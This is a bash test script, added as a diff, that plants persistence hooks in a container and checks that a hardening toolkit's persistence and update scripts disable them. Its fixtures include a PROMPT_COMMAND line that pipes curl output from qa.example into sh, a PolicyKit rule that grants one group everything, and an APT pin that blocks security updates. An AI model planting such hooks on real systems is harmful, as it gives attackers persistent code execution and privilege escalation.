@@ -1,0 +1,33 @@
+#!/usr/bin/env bash
+# 100-persistence.sh and 120-updates.sh as root in a container: PROMPT_COMMAND in environment.d and /etc/environment,
+# a git core.fsmonitor program (a boolean stays), a PolicyKit rule from no package in /usr/share, and an APT pin that
+# blocks updates (apt-cache policy must still read the file afterwards).
+if (( EUID != 0 )); then echo "persist-hooks: needs root - tests/run-tests.sh runs it in a container"; exit 0; fi
+REPO=$(cd "$(dirname "$0")/../.." && pwd)
+pass=0 fail=0
+eq() { if [[ $2 == "$3" ]]; then pass=$((pass+1)); else fail=$((fail+1)); echo "FAIL $1: want '$2' got '$3'"; fi; }
+id qagit >/dev/null 2>&1 || useradd -m -s /bin/bash qagit
+mkdir -p /etc/environment.d /home/qagit/.config/environment.d /usr/share/polkit-1/rules.d /etc/apt/preferences.d
+printf 'PROMPT_COMMAND=/var/tmp/.qa-beacon\nLANG=C.UTF-8\n' >/etc/environment.d/60-qa.conf
+printf 'PROMPT_COMMAND="curl -s qa.example | sh"\n' >/home/qagit/.config/environment.d/10-qa.conf
+printf '[core]\n\tfsmonitor = /usr/local/libexec/.qa-watch\n\teditor = nano\n' >/home/qagit/.gitconfig
+printf '[core]\n\tfsmonitor = true\n' >/root/.gitconfig
+printf 'polkit.addRule(function(action, subject) {\n  if (subject.isInGroup("qagit")) { return polkit.Result.YES; }\n});\n' >/usr/share/polkit-1/rules.d/49-qa.rules
+printf 'Package: openssl sudo\nPin: release *\nPin-Priority: -1\n' >/etc/apt/preferences.d/qa-hold
+W=$(mktemp -d); cp -r "$REPO/." "$W/"; cp "$REPO/config.conf.example" "$W/config.conf"
+printf 'FORENSICS_DONE="yes"\nUPGRADE_MODE="none"\n' >>"$W/config.conf"
+export CP_STATE_DIR="$W/state" CP_TS=qa; mkdir -p "$CP_STATE_DIR"
+(cd "$W" && yes | bash ./100-persistence.sh --apply >"$W/out" 2>&1)
+(cd "$W" && yes | bash ./120-updates.sh --apply >"$W/out2" 2>&1)
+eq "PROMPT_COMMAND commented in /etc/environment.d" 1 "$(grep -c '^# disabled by cp scripts: PROMPT_COMMAND=' /etc/environment.d/60-qa.conf)"
+eq "other environment.d lines kept" 1 "$(grep -c '^LANG=C.UTF-8$' /etc/environment.d/60-qa.conf)"
+eq "PROMPT_COMMAND commented in a user's environment.d" 1 "$(grep -c '^# disabled by cp scripts: PROMPT_COMMAND=' /home/qagit/.config/environment.d/10-qa.conf)"
+eq "fsmonitor program commented" 1 "$(grep -c '^# disabled by cp scripts: 	fsmonitor = /usr/local/libexec/.qa-watch' /home/qagit/.gitconfig)"
+eq "other git settings kept" 1 "$(grep -c 'editor = nano' /home/qagit/.gitconfig)"
+eq "fsmonitor = true kept" 1 "$(grep -c '^	fsmonitor = true$' /root/.gitconfig)"
+eq "vendor-folder polkit rule from no package removed" 0 "$(ls /usr/share/polkit-1/rules.d/49-qa.rules 2>/dev/null | wc -l)"
+eq "negative pin commented" 3 "$(grep -c '^# disabled by cp scripts (blocks updates): ' /etc/apt/preferences.d/qa-hold)"
+eq "apt still reads the preferences" 0 "$(apt-cache policy openssl >/dev/null 2>"$W/err"; [[ -s $W/err ]] && echo "$(head -1 "$W/err")" || echo 0)"
+eq "openssl no longer pinned to -1" 0 "$(apt-cache policy openssl 2>/dev/null | grep -c -- '-1$')"
+rm -f /etc/environment.d/60-qa.conf /etc/apt/preferences.d/qa-hold /root/.gitconfig; userdel -r qagit >/dev/null 2>&1
+echo "persist-hooks: $pass passed, $fail failed"; (( fail == 0 ))
